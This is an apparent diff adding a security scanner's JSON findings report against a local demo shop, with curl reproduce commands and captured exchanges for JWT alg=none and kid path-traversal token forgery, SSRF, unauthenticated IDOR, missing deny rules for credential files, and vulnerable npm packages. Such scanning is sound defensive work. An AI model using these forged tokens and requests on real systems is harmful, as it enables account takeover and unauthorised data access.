+      "finding": "jwt-none|JWT alg=none accepted: unsigned token authenticates as admin|http://127.0.0.1:8765/api/profile",
+      "check": "jwt-none",
+      "title": "JWT alg=none accepted: unsigned token authenticates as admin",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/api/profile",
+      "evidence": "alg=none token (role=admin) -> HTTP 200 {\"user\": \"aegisops-probe\", \"role\": \"admin\", \"secret\": \"demo-admin-data\"}; role=user control -> HTTP 200 without admin markers",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/profile",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Authorization": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9."
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"user\": \"aegisops-probe\", \"role\": \"admin\", \"secret\": \"demo-admin-data\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/profile",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Authorization": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJ1c2VyIn0."
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"user\": \"aegisops-probe\", \"role\": \"user\"}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.'",
+        "curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJ1c2VyIn0.'"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.'",
+        "curl -i http://127.0.0.1:8765/api/profile -H 'Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJ1c2VyIn0.'"
+      ],
+      "sha256": "d0026dc5bce3f1ecbd1bc7ed2a132bb44e285a2645adc8b73601e77b061b2e8b"
+    },
+    {
+      "finding": "jwt-kid|JWT kid path traversal: empty-key token authenticates as admin|http://127.0.0.1:8765/api/profile2",
+      "check": "jwt-kid",
+      "title": "JWT kid path traversal: empty-key token authenticates as admin",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/api/profile2",
+      "evidence": "control kid=key1 wrong-key -> HTTP 401; kid=../../dev/null signed with empty key -> HTTP 200 {\"user\": \"aegisops-probe\", \"role\": \"admin\", \"secret\": \"demo-admin-data\"}",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/profile2",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.w58UoDVPz9b-gbaAUA6WLm3D8t6HxKNzvgeNeBB-57c"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 401,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"error\": \"invalid token\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/profile2",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.0k5o_6s-LNWlnOzRlnZkf1Hk5VlZylobSJwsWOGwDg0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"user\": \"aegisops-probe\", \"role\": \"admin\", \"secret\": \"demo-admin-data\"}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.w58UoDVPz9b-gbaAUA6WLm3D8t6HxKNzvgeNeBB-57c'",
+        "curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.0k5o_6s-LNWlnOzRlnZkf1Hk5VlZylobSJwsWOGwDg0'"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImtleTEifQ.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.w58UoDVPz9b-gbaAUA6WLm3D8t6HxKNzvgeNeBB-57c'",
+        "curl -i http://127.0.0.1:8765/api/profile2 -H 'Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6Ii4uLy4uL2Rldi9udWxsIn0.eyJzdWIiOiJhZWdpc29wcy1wcm9iZSIsInJvbGUiOiJhZG1pbiJ9.0k5o_6s-LNWlnOzRlnZkf1Hk5VlZylobSJwsWOGwDg0'"
+      ],
+      "sha256": "7f890113c2d618b911b00fccb5bba3a40e512d1aaa8698e9791ffcbba1553ed8"
+    },
+    {
+      "finding": "ssrf|SSRF: URL-fetch endpoint reads internal service (guard fail-open)|http://127.0.0.1:8765/fetch?url=",
+      "check": "ssrf",
+      "title": "SSRF: URL-fetch endpoint reads internal service (guard fail-open)",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/fetch?url=",
+      "evidence": "internal canary returned via http://127.0.0.1:8765/internal-canary; http://localhost:8765/internal-canary",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/fetch?url=http%3A%2F%2F127.0.0.1%3A8765%2Finternal-canary",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "AEGISOPS-INTERNAL-CANARY secret=demo-internal",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/fetch?url=http%3A%2F%2Flocalhost%3A8765%2Finternal-canary",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "AEGISOPS-INTERNAL-CANARY secret=demo-internal",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2F127.0.0.1%3A8765%2Finternal-canary'",
+        "curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2Flocalhost%3A8765%2Finternal-canary'"
+      ],
+      "reproduce": [
+        "curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2F127.0.0.1%3A8765%2Finternal-canary'",
+        "curl -i 'http://127.0.0.1:8765/fetch?url=http%3A%2F%2Flocalhost%3A8765%2Finternal-canary'"
+      ],
+      "sha256": "9927e517e5fb621a173765f3b406bdfdd7c8307f3647da13dac96ab1bb9e3b7c"
+    },
+    {
+      "finding": "idor-bac|Unauthenticated IDOR: sequential order objects readable and writable|http://127.0.0.1:8765/api/orders/{id}",
+      "check": "idor-bac",
+      "title": "Unauthenticated IDOR: sequential order objects readable and writable",
+      "severity": "critical",
+      "target": "http://127.0.0.1:8765/api/orders/{id}",
+      "evidence": "GET /api/orders/1001 and /1002 -> 200 unauthenticated, distinct bodies containing email PII; PUT /api/orders/1001 -> HTTP 200",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/orders/1001",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 1001, \"email\": \"alice@example.com\", \"item\": \"book\", \"total\": 42, \"state\": \"placed\", \"owner\": \"alice\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/api/orders/1002",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"id\": 1002, \"email\": \"bob@example.com\", \"item\": \"lamp\", \"total\": 87, \"state\": \"placed\", \"owner\": \"bob\"}",
+          "response_body_truncated": false
+        },
+        {
+          "method": "PUT",
+          "url": "http://127.0.0.1:8765/api/orders/1001",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0",
+            "Content-Type": "application/json"
+          },
+          "request_body": "{}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "application/json",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "{\"updated\": true}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/api/orders/1001",
+        "curl -i http://127.0.0.1:8765/api/orders/1002",
+        "curl -i -X PUT http://127.0.0.1:8765/api/orders/1001 -H 'Content-Type: application/json' --data '{}'"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/api/orders/1001",
+        "curl -i http://127.0.0.1:8765/api/orders/1002",
+        "curl -i -X PUT http://127.0.0.1:8765/api/orders/1001 -H 'Content-Type: application/json' --data '{}'"
+      ],
+      "sha256": "cb58cb17c2b290cf2c07cd3a882f4992ada7cab4d0bea60f191b1d966c29c2e3"
+    },
+    {
+      "finding": "exposed-files|Server config does not block sensitive paths|apache.conf",
+      "check": "exposed-files",
+      "title": "Server config does not block sensitive paths",
+      "severity": "high",
+      "target": "apache.conf",
+      "evidence": "apache config has no deny rule for: /.env, /.git/config, /.aws/credentials, /backup.sql",
+      "exchanges": [
+        {
+          "method": "SCAN",
+          "url": "apache.conf",
+          "request_headers": {},
+          "request_body": "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans apache.conf; finding: Server config does not block sensitive paths",
+          "status": 200,
+          "response_headers": {
+            "Content-Type": "text/plain"
+          },
+          "response_body": "# Demo shop Apache config (weak) \u2014 config-as-code scan target.\n<VirtualHost *:80>\n    ServerName shop.example\n    DocumentRoot /var/www/shop\n    <IfModule mod_headers.c>\n        Header always set X-Content-Type-Options \"nosniff\"\n    </IfModule>\n</VirtualHost>\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans apache.conf; finding: Server config does not block sensitive paths"
+      ],
+      "reproduce": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans apache.conf; finding: Server config does not block sensitive paths"
+      ],
+      "sha256": "8975e858d4dbd2ac911e3ba8726687cb1ccbb9cdd32eeacdb502c32758210d41"
+    },
+    {
+      "finding": "exposed-files|Server config does not block sensitive paths|nginx.conf",
+      "check": "exposed-files",
+      "title": "Server config does not block sensitive paths",
+      "severity": "high",
+      "target": "nginx.conf",
+      "evidence": "nginx config has no deny rule for: /.env, /.git/config, /.aws/credentials, /backup.sql",
+      "exchanges": [
+        {
+          "method": "SCAN",
+          "url": "nginx.conf",
+          "request_headers": {},
+          "request_body": "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: Server config does not block sensitive paths",
+          "status": 200,
+          "response_headers": {
+            "Content-Type": "text/plain"
+          },
+          "response_body": "# Demo shop nginx config (weak, pre-remediation) \u2014 config-as-code scan target.\nserver {\n    listen 80;\n    server_name shop.example;\n    root /var/www/shop;\n\n    add_header Access-Control-Allow-Origin \"*\" always;\n    add_header X-Frame-Options \"SAMEORIGIN\" always;\n\n    location / {\n        try_files $uri $uri/ =404;\n    }\n}\n",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: Server config does not block sensitive paths"
+      ],
+      "reproduce": [
+        "python3 -m aegisops.agent --config-dir /home/hatch/workspace/hackathons/agent-project/demo/configs # re-scans nginx.conf; finding: Server config does not block sensitive paths"
+      ],
+      "sha256": "77b5d7fafe88e2d614fd5f495adf32e9a20ad72c9800cb7df9f2661befabb488"
+    },
+    {
+      "finding": "dependencies|express 4.17.1 affected by GHSA-qw6h-vgh9-j6wx|npm:express@4.17.1",
+      "check": "dependencies",
+      "title": "express 4.17.1 affected by GHSA-qw6h-vgh9-j6wx",
+      "severity": "high",
+      "target": "npm:express@4.17.1",
+      "evidence": "",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "https://api.osv.dev/v1/querybatch",
+          "request_headers": {
+            "Content-Type": "application/json",
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "content-type": "application/json",
+            "date": "Tue, 08 Dec 2026 08:20:35 GMT",
+            "server": "Google Frontend",
+            "x-cloud-trace-context": "3876c44a7a90c595ca0690bb3f7b06ff/4405783885582876338",
+            "traceparent": "00-3876c44a7a90c595ca0690bb3f7b06ff-3d247d19e14ebeb2-00",
+            "alt-svc": "h3=\":443\"; ma=2592000,h3-29=\":443\"; ma=2592000",
+            "grpc-status": "0",
+            "grpc-message": "",
+            "Content-Length": "457",
+            "x-envoy-decorator-operation": "ingress QueryAffectedBatch",
+            "Connection": "close"
+          },
+          "response_body": "{\"results\":[{\"vulns\":[{\"id\":\"GHSA-29mw-wpgm-hmr9\",\"modified\":\"2025-09-29T21:12:31.102523Z\"},{\"id\":\"GHSA-35jh-r3h4-6jhm\",\"modified\":\"2026-10-17T02:55:38.085813Z\"},{\"id\":\"GHSA-r5fr-rjxr-66jc\",\"modified\":\"2026-10-17T02:56:15.633068Z\"},{\"id\":\"GHSA-xxjr-mmjv-4gpg\",\"modified\":\"2026-11-04T03:15:10.832238Z\"}]},{\"vulns\":[{\"id\":\"GHSA-qw6h-vgh9-j6wx\",\"modified\":\"2026-09-10T03:50:18.298562Z\"},{\"id\":\"GHSA-rv95-896h-c2vc\",\"modified\":\"2026-09-10T03:50:10.750068Z\"}]}]}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "sha256": "ae160fef3db0651ac22cd052892c579afd06ff6874f92419251d06704e042d3c"
+    },
+    {
+      "finding": "dependencies|express 4.17.1 affected by GHSA-rv95-896h-c2vc|npm:express@4.17.1",
+      "check": "dependencies",
+      "title": "express 4.17.1 affected by GHSA-rv95-896h-c2vc",
+      "severity": "high",
+      "target": "npm:express@4.17.1",
+      "evidence": "",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "https://api.osv.dev/v1/querybatch",
+          "request_headers": {
+            "Content-Type": "application/json",
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "content-type": "application/json",
+            "date": "Tue, 08 Dec 2026 08:20:35 GMT",
+            "server": "Google Frontend",
+            "x-cloud-trace-context": "3876c44a7a90c595ca0690bb3f7b06ff/4405783885582876338",
+            "traceparent": "00-3876c44a7a90c595ca0690bb3f7b06ff-3d247d19e14ebeb2-00",
+            "alt-svc": "h3=\":443\"; ma=2592000,h3-29=\":443\"; ma=2592000",
+            "grpc-status": "0",
+            "grpc-message": "",
+            "Content-Length": "457",
+            "x-envoy-decorator-operation": "ingress QueryAffectedBatch",
+            "Connection": "close"
+          },
+          "response_body": "{\"results\":[{\"vulns\":[{\"id\":\"GHSA-29mw-wpgm-hmr9\",\"modified\":\"2025-09-29T21:12:31.102523Z\"},{\"id\":\"GHSA-35jh-r3h4-6jhm\",\"modified\":\"2026-10-17T02:55:38.085813Z\"},{\"id\":\"GHSA-r5fr-rjxr-66jc\",\"modified\":\"2026-10-17T02:56:15.633068Z\"},{\"id\":\"GHSA-xxjr-mmjv-4gpg\",\"modified\":\"2026-11-04T03:15:10.832238Z\"}]},{\"vulns\":[{\"id\":\"GHSA-qw6h-vgh9-j6wx\",\"modified\":\"2026-09-10T03:50:18.298562Z\"},{\"id\":\"GHSA-rv95-896h-c2vc\",\"modified\":\"2026-09-10T03:50:10.750068Z\"}]}]}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "sha256": "53a254f9d46b6cfdd21ac55b9e0bd4bb733a70c5245f2a0e4ecae0674f617461"
+    },
+    {
+      "finding": "dependencies|lodash 4.17.20 affected by GHSA-29mw-wpgm-hmr9|npm:lodash@4.17.20",
+      "check": "dependencies",
+      "title": "lodash 4.17.20 affected by GHSA-29mw-wpgm-hmr9",
+      "severity": "high",
+      "target": "npm:lodash@4.17.20",
+      "evidence": "",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "https://api.osv.dev/v1/querybatch",
+          "request_headers": {
+            "Content-Type": "application/json",
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "content-type": "application/json",
+            "date": "Tue, 08 Dec 2026 08:20:35 GMT",
+            "server": "Google Frontend",
+            "x-cloud-trace-context": "3876c44a7a90c595ca0690bb3f7b06ff/4405783885582876338",
+            "traceparent": "00-3876c44a7a90c595ca0690bb3f7b06ff-3d247d19e14ebeb2-00",
+            "alt-svc": "h3=\":443\"; ma=2592000,h3-29=\":443\"; ma=2592000",
+            "grpc-status": "0",
+            "grpc-message": "",
+            "Content-Length": "457",
+            "x-envoy-decorator-operation": "ingress QueryAffectedBatch",
+            "Connection": "close"
+          },
+          "response_body": "{\"results\":[{\"vulns\":[{\"id\":\"GHSA-29mw-wpgm-hmr9\",\"modified\":\"2025-09-29T21:12:31.102523Z\"},{\"id\":\"GHSA-35jh-r3h4-6jhm\",\"modified\":\"2026-10-17T02:55:38.085813Z\"},{\"id\":\"GHSA-r5fr-rjxr-66jc\",\"modified\":\"2026-10-17T02:56:15.633068Z\"},{\"id\":\"GHSA-xxjr-mmjv-4gpg\",\"modified\":\"2026-11-04T03:15:10.832238Z\"}]},{\"vulns\":[{\"id\":\"GHSA-qw6h-vgh9-j6wx\",\"modified\":\"2026-09-10T03:50:18.298562Z\"},{\"id\":\"GHSA-rv95-896h-c2vc\",\"modified\":\"2026-09-10T03:50:10.750068Z\"}]}]}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "sha256": "20f19265648c7f41c0dbab6d83f5118e5ad6882d44c248539e45e682e979d612"
+    },
+    {
+      "finding": "dependencies|lodash 4.17.20 affected by GHSA-35jh-r3h4-6jhm|npm:lodash@4.17.20",
+      "check": "dependencies",
+      "title": "lodash 4.17.20 affected by GHSA-35jh-r3h4-6jhm",
+      "severity": "high",
+      "target": "npm:lodash@4.17.20",
+      "evidence": "",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "https://api.osv.dev/v1/querybatch",
+          "request_headers": {
+            "Content-Type": "application/json",
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "content-type": "application/json",
+            "date": "Tue, 08 Dec 2026 08:20:35 GMT",
+            "server": "Google Frontend",
+            "x-cloud-trace-context": "3876c44a7a90c595ca0690bb3f7b06ff/4405783885582876338",
+            "traceparent": "00-3876c44a7a90c595ca0690bb3f7b06ff-3d247d19e14ebeb2-00",
+            "alt-svc": "h3=\":443\"; ma=2592000,h3-29=\":443\"; ma=2592000",
+            "grpc-status": "0",
+            "grpc-message": "",
+            "Content-Length": "457",
+            "x-envoy-decorator-operation": "ingress QueryAffectedBatch",
+            "Connection": "close"
+          },
+          "response_body": "{\"results\":[{\"vulns\":[{\"id\":\"GHSA-29mw-wpgm-hmr9\",\"modified\":\"2025-09-29T21:12:31.102523Z\"},{\"id\":\"GHSA-35jh-r3h4-6jhm\",\"modified\":\"2026-10-17T02:55:38.085813Z\"},{\"id\":\"GHSA-r5fr-rjxr-66jc\",\"modified\":\"2026-10-17T02:56:15.633068Z\"},{\"id\":\"GHSA-xxjr-mmjv-4gpg\",\"modified\":\"2026-11-04T03:15:10.832238Z\"}]},{\"vulns\":[{\"id\":\"GHSA-qw6h-vgh9-j6wx\",\"modified\":\"2026-09-10T03:50:18.298562Z\"},{\"id\":\"GHSA-rv95-896h-c2vc\",\"modified\":\"2026-09-10T03:50:10.750068Z\"}]}]}",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "reproduce": [
+        "curl -i -X POST https://api.osv.dev/v1/querybatch -H 'Content-Type: application/json' --data '{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}'"
+      ],
+      "sha256": "2c37e01760a001ecb7681b681cb126ad03e4075b24b62849e53c4dfc7a78ff41"
+    },
+    {
+      "finding": "dependencies|lodash 4.17.20 affected by GHSA-r5fr-rjxr-66jc|npm:lodash@4.17.20",
+      "check": "dependencies",
+      "title": "lodash 4.17.20 affected by GHSA-r5fr-rjxr-66jc",
+      "severity": "high",
+      "target": "npm:lodash@4.17.20",
+      "evidence": "",
+      "exchanges": [
+        {
+          "method": "POST",
+          "url": "https://api.osv.dev/v1/querybatch",
+          "request_headers": {
+            "Content-Type": "application/json",
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "{\"queries\": [{\"package\": {\"name\": \"lodash\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.20\"}, {\"package\": {\"name\": \"express\", \"ecosystem\": \"npm\"}, \"version\": \"4.17.1\"}]}",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "content-type": "application/json",
+            "date": "Tue, 08 Dec 2026 08:20:35 GMT",
+            "server": "Google Frontend",
